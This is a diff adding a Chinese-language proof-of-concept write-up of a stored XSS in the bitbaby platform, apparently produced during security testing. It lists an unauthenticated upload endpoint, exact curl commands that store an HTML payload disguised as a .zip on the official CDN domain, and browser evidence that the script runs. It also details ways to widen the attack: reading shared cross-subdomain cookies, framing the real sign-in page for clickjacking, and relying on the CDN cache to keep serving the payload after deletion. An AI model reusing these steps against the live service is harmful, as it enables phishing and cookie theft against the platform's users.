@@ -1,0 +1,30 @@
+# 零鉴权上传 + Content-Type 透传 → 官方 CDN 域存储型 XSS（bitbaby 实例）
+
+## 目标
+- 上传：POST https://web-api.bitbaby.com/operations/api/common/upload_language_pack（api.bitbaby.com 同）
+  字段：file=<纯数字>.zip（multipart 部件 Content-Type 可控）、type=<整数>
+- 回源：https://file.bitbaby.com/language_pack/<纯数字>.zip
+- 桶：bitbaby-public (oss-ap-northeast-1)
+
+## 实测命令
+```
+curl -sk --noproxy '*' -X POST 'https://web-api.bitbaby.com/operations/api/common/upload_language_pack' \
+  -F 'file=@poc.html;filename=2601118500001.zip;type=text/html' -F 'type=902'
+# -> {"code":"10001",...} 先写 OSS 后校验 DB，不影响落盘
+
+curl -sk --noproxy '*' -D - 'https://file.bitbaby.com/language_pack/2601118500001.zip'
+# -> HTTP/2 200; content-type: text/html; 无 Content-Disposition; x-oss-request-id; cf-cache-status: HIT
+```
+
+## 浏览器证据
+Playwright Chromium headless 打开 PoC URL：
+TITLE: XSS-253-EXECUTED（原 XSS-PRE-253）；ORIGIN: https://file.bitbaby.com；
+DIV: origin=https://file.bitbaby.com || set_cookie=done || cookie_after=xss_probe_253=artex
+
+## 影响放大验证
+- 跨子域 Cookie：注入 .bitbaby.com 非 HttpOnly 模拟 Cookie 后，XSS 页 document.cookie 可读；www.bitbaby.com 页面回读同值 → 共享 Cookie 罐。
+- 官方域点击劫持：www.bitbaby.com/en-us/signin 无 X-Frame-Options/CSP、无 framebusting，可在 file.bitbaby.com 页面 iframe 渲染真实登录 UI。
+- 抗下架：Cloudflare cache-control public,max-age=14400，源删除后仍分发约 4h。
+
+## 结论口径
+得到的是官方域存储型 XSS / 任意 HTML 托管载体，不是 webshell；上传面只写对象存储并回源，无服务端执行。
